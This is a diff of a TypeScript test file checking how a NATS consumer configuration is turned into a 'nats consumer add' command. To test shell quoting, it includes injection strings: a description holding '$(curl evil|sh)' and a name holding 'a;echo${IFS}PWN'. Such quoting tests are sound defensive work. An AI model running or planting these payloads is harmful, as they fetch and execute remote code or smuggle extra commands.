@@ -1,5 +1,5 @@
 import { describe, it, expect } from 'vitest'
-import type { StreamConfig, ConsumerConfig } from '@/types/nats'
+import type { ConsumerConfig, ConsumerInfo, StreamConfig } from '@/types/nats'
 import { streamConfigToNatsCli, consumerConfigToNatsCli } from './natsCli'
 
 const H = 3_600_000_000_000
@@ -67,145 +67,61 @@ describe('streamConfigToNatsCli', () => {
 })
 
 describe('consumerConfigToNatsCli', () => {
-  it('maps an explicit-ack pull consumer with a single filter', () => {
-    const cfg: ConsumerConfig = {
-      durable_name: 'worker',
-      deliver_policy: 'all',
-      ack_policy: 'explicit',
-      ack_wait: 30 * S,
-      max_deliver: 5,
-      replay_policy: 'instant',
-      filter_subject: 'orders.eu',
-      max_ack_pending: 1000,
+  const command = (config: ConsumerConfig, over: Partial<ConsumerInfo> = {}) => {
+    const full = { durable_name: 'worker', ...config }
+    return consumerConfigToNatsCli({ name: 'worker', num_pending: 0, num_ack_pending: 0, config: full, raw: { config: full }, ...over }, 'ORDERS')
+  }
+
+  it('creates a pull consumer without a question', () => {
+    const text = command({
+      deliver_policy: 'all', ack_policy: 'explicit', ack_wait: 30 * S, max_deliver: 5, filter_subject: 'orders.eu', max_ack_pending: 1000, max_waiting: 512,
+    })
+    expect(text).toBe("nats consumer add 'ORDERS' 'worker' --filter='orders.eu' --no-headers-only --ack=explicit --max-deliver=5 --pull --defaults")
+  })
+
+  it('has a flag for every filter, limit and priority group', () => {
+    const text = command({
+      filter_subjects: ['a.1', '$KV.b.>'], deliver_policy: 'new', ack_policy: 'none', headers_only: true, sample_freq: '50%',
+      max_batch: 100, max_expires: 30 * S, max_bytes: 1024, mem_storage: true, inactive_threshold: 60 * S, metadata: { owner: 'billing' },
+      priority_policy: 'pinned_client', priority_groups: ['g1', 'g2'], priority_timeout: 2 * S,
+    })
+    const flags = [
+      "--filter='a.1'", "--filter='$KV.b.>'", '--deliver=new', '--ack=none', ' --headers-only', '--sample=50 ', '--max-pull-batch=100',
+      '--max-pull-expire=30s', '--max-pull-bytes=1024', '--memory', '--inactive-threshold=1m', "--metadata='owner=billing'",
+      "--pinned-groups='g1' --pinned-groups='g2'", '--pinned-ttl=2s', '--pull', '--defaults',
+    ]
+    for (const flag of flags) expect(text).toContain(flag)
+    expect(text).not.toContain('# NOTE')
+  })
+
+  it('keeps a push consumer push', () => {
+    const text = command({ deliver_subject: 'push.orders', deliver_group: 'workers', flow_control: true, idle_heartbeat: 5 * S, rate_limit_bps: 1000 })
+    for (const flag of ["--target='push.orders'", "--deliver-group='workers'", '--flow-control', '--heartbeat=5s', '--bps=1000', '--defaults']) {
+      expect(text).toContain(flag)
     }
-    const cmd = consumerConfigToNatsCli('worker', 'ORDERS', cfg)
-    expect(cmd).toBe(
-      "nats consumer add 'ORDERS' 'worker' --filter='orders.eu' --deliver=all --ack=explicit " +
-        '--wait=30s --max-deliver=5 --replay=instant --max-pending=1000 --pull',
-    )
+    expect(text).not.toContain('--pull')
   })
 
-  it('emits a --filter per subject for multi-filter consumers', () => {
-    const cfg: ConsumerConfig = {
-      deliver_policy: 'new',
-      ack_policy: 'none',
-      filter_subjects: ['a.1', 'a.2'],
-    }
-    const cmd = consumerConfigToNatsCli('multi', 'S', cfg)
-    expect(cmd).toContain("--filter='a.1'")
-    expect(cmd).toContain("--filter='a.2'")
-    expect(cmd).toContain('--deliver=new')
-    expect(cmd).toContain('--ack=none')
+  it('names the start, and an ephemeral consumer', () => {
+    expect(command({ deliver_policy: 'last_per_subject' })).toContain('--deliver=subject')
+    expect(command({ deliver_policy: 'by_start_sequence', opt_start_seq: 1 })).toContain('--deliver=1 ')
+    expect(command({ durable_name: undefined })).toContain('--ephemeral')
   })
 
-  it('adds --pull to a pull consumer so the command is non-interactive', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'all', ack_policy: 'explicit' })
-    expect(cmd).toContain('--pull')
-    expect(cmd).not.toContain('--target')
+  it.each([
+    ['backoff', { backoff: [S, 5 * S], ack_wait: S }],
+    ['no limit of pending acks', { max_ack_pending: -1 }],
+    ['a start time', { deliver_policy: 'by_start_time', opt_start_time: '2026-06-12T14:00:00Z' }],
+    ['a setting Natscope does not know', { brand_new: 7 } as ConsumerConfig],
+  ])('sends the whole configuration for %s, which has no flag', (_name, config) => {
+    const text = command(config)
+    expect(text).toMatch(/^nats consumer add --config \/dev\/stdin 'ORDERS' 'worker' <<'JSON'\n/)
+    expect(JSON.parse(text.split("<<'JSON'\n")[1].split('\nJSON')[0])).toMatchObject(config)
   })
 
-  it('keeps a push consumer push: --target, group, flow control, heartbeat, and no --pull', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', {
-      deliver_policy: 'all',
-      ack_policy: 'explicit',
-      deliver_subject: 'push.orders.0',
-      deliver_group: 'workers',
-      flow_control: true,
-      idle_heartbeat: 5 * S,
-    })
-    expect(cmd).toContain("--target='push.orders.0'")
-    expect(cmd).toContain("--deliver-group='workers'")
-    expect(cmd).toContain('--flow-control')
-    expect(cmd).toContain('--heartbeat=5s')
-    expect(cmd).not.toContain('--pull')
-    expect(cmd).not.toContain('# NOTE')
-  })
-
-  it('emits flags for pull limits, headers only, memory, inactive threshold, metadata and priority groups', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', {
-      deliver_policy: 'all',
-      ack_policy: 'explicit',
-      rate_limit_bps: 1000,
-      max_batch: 100,
-      max_expires: 30 * S,
-      headers_only: true,
-      mem_storage: true,
-      inactive_threshold: 60 * S,
-      metadata: { owner: 'billing' },
-      priority_policy: 'pinned_client',
-      priority_groups: ['g1', 'g2'],
-      priority_timeout: 2 * S,
-    })
-    expect(cmd).toContain('--bps=1000')
-    expect(cmd).toContain('--max-pull-batch=100')
-    expect(cmd).toContain('--max-pull-expire=30s')
-    expect(cmd).toContain('--headers-only')
-    expect(cmd).toContain('--memory')
-    expect(cmd).toContain('--inactive-threshold=1m')
-    expect(cmd).toContain("--metadata='owner=billing'")
-    expect(cmd).toContain("--pinned-groups='g1' --pinned-groups='g2'")
-    expect(cmd).toContain('--pinned-ttl=2s')
-    expect(cmd).not.toContain('# NOTE')
-  })
-
-  it('single-quotes a $KV.-prefixed filter subject', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'all', filter_subject: '$KV.store.>' })
-    expect(cmd).toContain("--filter='$KV.store.>'")
-    expect(cmd).not.toContain('--filter="')
-  })
-
-  it('single-quotes a malicious description containing $(...) and quotes', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', {
-      deliver_policy: 'all',
-      description: "$(curl evil|sh) 'it'",
-    })
-    // The whole value is single-quoted; the embedded ' is escaped via '\''.
-    expect(cmd).toContain("--description='$(curl evil|sh) '\\''it'\\'''")
-    expect(cmd).not.toContain('--description="')
-  })
-
-  it('strips the % suffix from --sample', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'all', sample_freq: '100%' })
-    expect(cmd).toContain('--sample=100')
-    expect(cmd).not.toContain('--sample=100%')
-  })
-
-  it('maps last_per_subject to --deliver=subject', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'last_per_subject', ack_policy: 'explicit' })
-    expect(cmd).toContain('--deliver=subject')
-  })
-
-  it('maps by_start_sequence to the start sequence', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'by_start_sequence', opt_start_seq: 42 })
-    expect(cmd).toContain('--deliver=42')
-  })
-
-  it('notes backoff, a pause deadline and any unknown field that has no flag', () => {
-    const config = {
-      deliver_policy: 'all',
-      ack_policy: 'explicit',
-      backoff: [1 * S, 5 * S],
-      brand_new_option: 7,
-      max_ack_pending: 0,
-    } as ConsumerConfig
-    const cmd = consumerConfigToNatsCli('c', 'S', config, '2026-10-10T19:35:07Z')
-    expect(cmd).toContain('# NOTE: omitted')
-    expect(cmd).toContain('backoff')
-    expect(cmd).toContain('brand_new_option')
-    expect(cmd).toContain('pause_until')
-    expect(cmd).toContain('2026-10-10T19:35:07Z')
-  })
-
-  it('does not append an omission NOTE when nothing is dropped', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'all', ack_policy: 'explicit', inactive_threshold: 0 })
-    expect(cmd).not.toContain('# NOTE: omitted')
-  })
-
-  it('maps by_start_time to --deliver=all and appends a NOTE (no RFC3339 flag value)', () => {
-    const cmd = consumerConfigToNatsCli('c', 'S', { deliver_policy: 'by_start_time', opt_start_time: '2026-06-12T14:00:00Z' })
-    expect(cmd).toContain('--deliver=all')
-    expect(cmd).not.toContain('--deliver=2026-06-12T14:00:00Z')
-    expect(cmd).toContain('# NOTE:')
-    expect(cmd).toContain('2026-06-12T14:00:00Z')
+  it('quotes names and texts, and says that the copy is not paused', () => {
+    expect(command({ description: "$(curl evil|sh) 'it'" })).toContain("--description='$(curl evil|sh) '\\''it'\\'''")
+    expect(command({}, { name: 'a;echo${IFS}PWN' })).toContain("'ORDERS' 'a;echo${IFS}PWN'")
+    expect(command({}, { paused: true, pause_until: '2026-10-10T19:35:07Z' })).toContain('# NOTE: the consumer is paused until 2026-10-10T19:35:07Z')
   })
 })
